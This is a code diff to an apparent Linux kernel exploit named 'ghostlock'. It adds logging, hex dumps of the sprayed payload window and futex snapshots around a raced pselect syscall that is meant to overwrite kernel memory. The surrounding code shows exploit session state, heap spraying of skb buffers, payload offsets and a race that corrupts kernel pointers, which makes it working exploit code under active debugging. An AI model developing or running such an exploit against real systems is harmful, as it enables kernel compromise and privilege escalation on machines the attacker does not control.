@@ -151,6 +151,7 @@ namespace ghostlock::route::select_stack {
 #include "route/route_lifecycle.hpp"
 #include "route/select_stack_route.h"
 #include "route/tcp_zerocopy_route.h"
+#include "support/trial_log.hpp"
 
 using namespace ghostlock;
 
@@ -369,6 +370,7 @@ namespace ghostlock::route {
     }
 
     static int32_t select_stack_build_fdsets(select_stack::SelectStackRoute *context) {
+        support::trial_stage("deposit_begin");
         select_stack::FdSet *in = &context->input_set;
         select_stack::FdSet *out = &context->output_set;
         select_stack::FdSet *ex = &context->exception_set;
@@ -420,6 +422,35 @@ namespace ghostlock::route {
                 },
                 session::g_exploit_session.heap.skb_buffer.get(),
                 kernel::SKB_SEND_SIZE, kLockSlotZeroAttempts);
+            /* pass6.2 (owner addendum item 4): dump the full 4KB source window
+             * that maps to the slot region under BOTH landing conventions, so
+             * post-run analysis can compare exactly what the kernel should have
+             * received (a landing miss is then inferable from this side). */
+            {
+                const unsigned char *pbuf =
+                        session::g_exploit_session.heap.skb_buffer.get();
+                if (pbuf != nullptr) {
+                    constexpr std::size_t kSlotPage = 0x1000;
+                    const long long deltas[2] = {attack::kPayloadDeltaSelect,
+                                                 attack::kPayloadDeltaTcp};
+                    const char *tags[2] = {"slot_src_conv_select",
+                                           "slot_src_conv_tcp"};
+                    for (int d = 0; d < 2; d++) {
+                        const long long off =
+                                static_cast<long long>(
+                                        attack::kSprayLockAreaBase) -
+                                deltas[d];
+                        if (off >= 0 &&
+                            static_cast<unsigned long long>(off) + kSlotPage <=
+                                    kernel::SKB_SEND_SIZE) {
+                            support::trial_hexmap(
+                                tags[d], static_cast<std::size_t>(off),
+                                pbuf + static_cast<std::size_t>(off), kSlotPage);
+                        }
+                    }
+                }
+            }
+            support::trial_stage("lockslot_zerocheck_done");
             if (!pick.ok) {
                 pr_warning("pselect deposit_check mode=abort va=%016zx "
                            "class=sprayed reason=lock-slot-nonzero name=lock\n",
@@ -588,6 +619,7 @@ namespace ghostlock::route {
                                         w->word, w->value, w->name);
             }
         }
+        support::trial_stage("deposit_done");
         return 0;
     }
 } // namespace ghostlock::route
@@ -639,6 +671,7 @@ namespace ghostlock::route::select_stack {
                 (unsigned long long) route::fdset_get_word(exception_set.raw(), 1),
                 (unsigned long long) route::fdset_get_word(exception_set.raw(), 2),
                 (unsigned long long) route::fdset_get_word(exception_set.raw(), 3));
+        support::trial_stage("route_setup_done");
 
         /* The route may replace low fds, including stdout and stderr. */
         route::open_selected_fds(input_set.raw(), output_set.raw(), exception_set.raw(),
@@ -704,6 +737,16 @@ namespace ghostlock::route::select_stack {
              * overwritten by kernel pointers). */
             race->consumer_go.store(attempt);
 
+            /* pass6.2: durable ENTER banner + word snapshot immediately
+             * before the armed syscall (owner addendum items 1-3). */
+            {
+                char stage_tag[64];
+                snprintf(stage_tag, sizeof(stage_tag), "preselect_enter#%d",
+                         attempt);
+                support::trial_stage(stage_tag);
+            }
+            support::trial_futex_snap("preselect_enter", &race->wait_futex,
+                                      &race->target_futex, &race->chain_futex);
             pr_info("pselect pre-select attempt=%d/%d compact=%d +%.0fms\n",
                     attempt, attempts, layout.compact_waiter.value_or(0),
                     route::fops_elapsed_ms(&route_t0));
@@ -729,9 +772,21 @@ namespace ghostlock::route::select_stack {
             }
             select_errno = errno;
             route::restore_standard_io(stdio_backup);
-            pr_info("pselect post-select attempt=%d/%d compact=%d +%.0fms ret=%d\n",
+            pr_info("pselect post-select attempt=%d/%d compact=%d +%.0fms ret=%d "
+                    "errno=%d\n",
                     attempt, attempts, layout.compact_waiter.value_or(0),
-                    route::fops_elapsed_ms(&route_t0), select_result);
+                    route::fops_elapsed_ms(&route_t0), select_result,
+                    select_errno);
+            /* pass6.2: durable RETURN banner + word snapshot immediately after
+             * the armed syscall returned (ret/errno on the line above). */
+            {
+                char stage_tag[64];
+                snprintf(stage_tag, sizeof(stage_tag), "preselect_return#%d",
+                         attempt);
+                support::trial_stage(stage_tag);
+            }
+            support::trial_futex_snap("preselect_return", &race->wait_futex,
+                                      &race->target_futex, &race->chain_futex);
             race->consumer_go.store(0);
 
             const int32_t calls = race->consumer_calls.load();
